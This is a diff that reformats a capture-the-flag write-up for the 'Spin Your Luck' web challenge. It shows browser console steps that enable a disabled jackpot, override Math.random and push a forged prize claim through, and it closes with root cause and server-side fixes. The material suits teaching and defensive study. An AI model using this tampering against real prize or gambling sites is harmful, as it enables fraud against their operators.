@@ -1,374 +1,91 @@
-\# 🎰 Spin Your Luck — Client-Side Logic Manipulation
+# Spin Your Luck (100)
 
+**Event:** TCS HackQuest Season 11
+**Category:** Client-side logic / web
+**Flag:** `HQ11{e655c7247d9e847fc21a1bc5850e2120}`
 
+## Challenge description
 
-\*\*Challenge:\*\* Spin Your Luck  
+A prize wheel with unlimited spins. The goal is to land on **GRAND JACKPOT**.
 
-\*\*Category:\*\* Web Exploitation  
+## Provided
 
-\*\*Difficulty:\*\* Easy (100 points)  
+- The challenge URL from the HackQuest dashboard (no files to download — everything needed ships in the page itself).
 
-\*\*Status:\*\* SOLVED ✅
+![Challenge card on the HackQuest dashboard](screenshots/01-challenge-card.png)
 
+![The wheel, with unlimited spins enabled](screenshots/02-wheel-unlimited-spins.png)
 
+## Approach
 
-\## Flag
+**Step 1: Check the network traffic.** Opened DevTools → Network and did one real spin. No `XHR`/`fetch` call fired during the spin itself, which means the outcome is decided entirely in the browser, not on a server. `wheel.js` was sitting right there in Sources.
 
+![Network tab — no backend call during a spin, wheel.js cached locally](screenshots/03-network-tab-no-backend-call.png)
 
+**Step 2: Read `wheel.js` in the Debugger.** The config at the top gives the whole game away, comment included:
 
-```text
-
-HQ11{e655c7247d9e847fc21a1bc5850e2120}
-
-```
-
-
-
-\## Challenge Overview
-
-
-
-The challenge presented a web-based prize wheel with unlimited spins. The objective was to win the GRAND JACKPOT and retrieve the flag.
-
-
-
-The application used weighted randomness to determine prize outcomes. Inspecting its JavaScript implementation revealed that the prize-selection logic and game configuration were exposed to the client.
-
-
-
-\## Reconnaissance
-
-
-
-Opened the challenge in a browser inside a Kali Linux VM.
-
-
-
-\- Inspected the Network tab in Developer Tools.
-
-\- Found no relevant XHR requests during ordinary spins.
-
-\- Identified `wheel.js` in the application source.
-
-
-
-\## Source Code Analysis
-
-
-
-The following configuration was particularly interesting:
-
-
-
-```javascript
-
-const WHEEL\_CONFIG = {
-
-&#x20;   jackpotEnabled: false,
-
-&#x20;   nearMissProbability: 0.5,
-
-&#x20;   spinDurationMs: 4700,
-
-&#x20;   minExtraTurns: 6
-
+```js
+const WHEEL_CONFIG = {
+  // Master switch for the top prize. While this stays false, selectSpinOutcome
+  // drops GRAND JACKPOT from the wheel, so an honest spin can never land on it.
+  jackpotEnabled: false,
+  nearMissProbability: 0.5,
+  spinDurationMs: 4700,
+  minExtraTurns: 6
 };
-
 ```
 
+![wheel.js in the Debugger — jackpotEnabled: false with the comment spelling it out](screenshots/04-wheeljs-debugger-config.png)
 
+A bit further down, the selection function literally filters the jackpot segment out of the pool whenever it's disabled:
 
-The jackpot was disabled by default.
-
-
-
-The prize-selection function contained:
-
-
-
-```javascript
-
+```js
 const pool = config.jackpotEnabled
-
-&#x20;   ? segments.slice()
-
-&#x20;   : segments.filter((seg) => !seg.isJackpot);
-
+  ? segments.slice()
+  : segments.filter((seg) => !seg.isJackpot);
 ```
 
+**Step 3: Everything is reachable from `window`.** The config, the segment list, and the selection function are all hanging off the global object: `window.WHEEL_CONFIG`, `window.WHEEL_SEGMENTS`, `window.selectSpinOutcome`. Nothing stops editing them straight from the console.
 
+**Step 4: Flip the config.**
 
-When the jackpot was disabled, it was excluded from the available prize pool.
-
-
-
-However, the application exposed its configuration globally:
-
-
-
-```javascript
-
-window.WHEEL\_CONFIG = WHEEL\_CONFIG;
-
-window.WHEEL\_SEGMENTS = WHEEL\_SEGMENTS;
-
-window.selectSpinOutcome = selectSpinOutcome;
-
+```js
+window.WHEEL_CONFIG.jackpotEnabled = true;
+window.WHEEL_CONFIG.nearMissProbability = 0;
 ```
 
+**Step 5: Verify before trusting it.** Checked with `console.table(window.WHEEL_CONFIG)`, then called the selection function directly instead of just assuming it would behave:
 
-
-This made it possible to manipulate the game directly through the browser console.
-
-
-
-\## Exploitation
-
-
-
-\### Step 1 — Enable the jackpot
-
-
-
-```javascript
-
-window.WHEEL\_CONFIG.jackpotEnabled = true;
-
+```js
+window.selectSpinOutcome(0.99, 0, window.WHEEL_CONFIG, window.WHEEL_SEGMENTS);
+// → segmentIndex: 7, segment.id: "GRAND_JACKPOT", isNearMiss: false
 ```
 
+**Step 6: Force the wheel's own randomness to agree.**
 
-
-\### Step 2 — Disable scripted near-misses
-
-
-
-```javascript
-
-window.WHEEL\_CONFIG.nearMissProbability = 0;
-
-```
-
-
-
-\### Step 3 — Verify the configuration
-
-
-
-```javascript
-
-console.table(window.WHEEL\_CONFIG);
-
-```
-
-
-
-The modified configuration showed:
-
-
-
-```text
-
-jackpotEnabled          true
-
-nearMissProbability     0
-
-```
-
-
-
-\### Step 4 — Test the outcome-selection function
-
-
-
-```javascript
-
-window.selectSpinOutcome(
-
-&#x20;   0.99,
-
-&#x20;   0,
-
-&#x20;   window.WHEEL\_CONFIG,
-
-&#x20;   window.WHEEL\_SEGMENTS
-
-);
-
-```
-
-
-
-The function returned:
-
-
-
-```text
-
-segmentIndex: 7
-
-segment.id: GRAND\_JACKPOT
-
-isNearMiss: false
-
-```
-
-
-
-This confirmed that the jackpot was now selectable.
-
-
-
-\### Step 5 — Override randomness
-
-
-
-Preserved the original random function and replaced it:
-
-
-
-```javascript
-
-window.\_\_originalRandom = Math.random;
-
+```js
+window.__originalRandom = Math.random;
 Math.random = () => 0.99;
-
 ```
 
+**Step 7: Spin it.** Clicked **SPIN THE WHEEL**. It landed clean on GRAND JACKPOT, the claim fired automatically (`POST /api/spins` then `POST /api/claim-jackpot` with the segment id), and the flag appeared in the console/UI.
 
+![Console steps above, then GRAND JACKPOT + flag on screen](screenshots/05-console-jackpot-flag.png)
 
-This forced the wheel's random-number generation to return `0.99`.
+## Flag
 
+`HQ11{e655c7247d9e847fc21a1bc5850e2120}`
 
+## Root cause
 
-With the jackpot enabled and near-misses disabled, the weighted selection consistently chose GRAND JACKPOT.
+The server trusts whatever outcome the client reports when claiming the prize, and the prize logic/config ships as plain, editable JavaScript.
 
+## Fix
 
+- Decide the prize server-side with a CSPRNG; never trust a client-reported outcome.
+- Store each spin's real result against its spin ID at the time of the spin.
+- Reject any claim whose segment doesn't match the stored result for that spin ID.
 
-\### Step 6 — Claim the jackpot
+## Tools used
 
-
-
-Clicked \*\*SPIN THE WHEEL\*\*.
-
-
-
-The application landed on GRAND JACKPOT and automatically triggered its claim function.
-
-
-
-Two backend requests were made:
-
-
-
-```http
-
-POST /api/spins
-
-```
-
-
-
-This generated a spin ID.
-
-
-
-Then:
-
-
-
-```http
-
-POST /api/claim-jackpot
-
-Content-Type: application/json
-
-```
-
-
-
-With the following payload:
-
-
-
-```json
-
-{
-
-&#x20;   "spinId": "<received-spin-id>",
-
-&#x20;   "segmentId": "GRAND\_JACKPOT"
-
-}
-
-```
-
-
-
-The claim was accepted, and the application displayed the flag.
-
-
-
-\## Flag Obtained
-
-
-
-```text
-
-HQ11{e655c7247d9e847fc21a1bc5850e2120}
-
-```
-
-
-
-\## Vulnerability Analysis
-
-
-
-The challenge demonstrated several weaknesses:
-
-
-
-1\. \*\*Client-side configuration exposure:\*\* Game settings were accessible through global JavaScript variables.
-
-2\. \*\*Client-side prize selection:\*\* The browser controlled the outcome-selection process.
-
-3\. \*\*Predictable randomness:\*\* `Math.random()` could be overridden through Developer Tools.
-
-4\. \*\*Insufficient server-side validation:\*\* The manipulated jackpot claim was accepted.
-
-
-
-\## Remediation
-
-
-
-\- Move prize selection entirely to the backend.
-
-\- Keep jackpot availability and prize weights server-side.
-
-\- Use a cryptographically secure random number generator on the server.
-
-\- Generate and store authoritative spin outcomes server-side.
-
-\- Associate spin IDs with their actual outcomes.
-
-\- Validate claims against stored spin records.
-
-\- Reject manipulated, replayed, or invalid claims.
-
-
-
-\## Conclusion
-
-
-
-By inspecting `wheel.js`, identifying the exposed configuration, enabling the jackpot, disabling scripted near-misses, and overriding `Math.random()`, I successfully manipulated the wheel into selecting GRAND JACKPOT.
-
-
-
-The application accepted the claim and returned the flag.
-
-
-
-\*\*Result: SOLVED ✅\*\*
-
+Browser DevTools (Network tab, Sources/Debugger, Console) — no external tools needed.
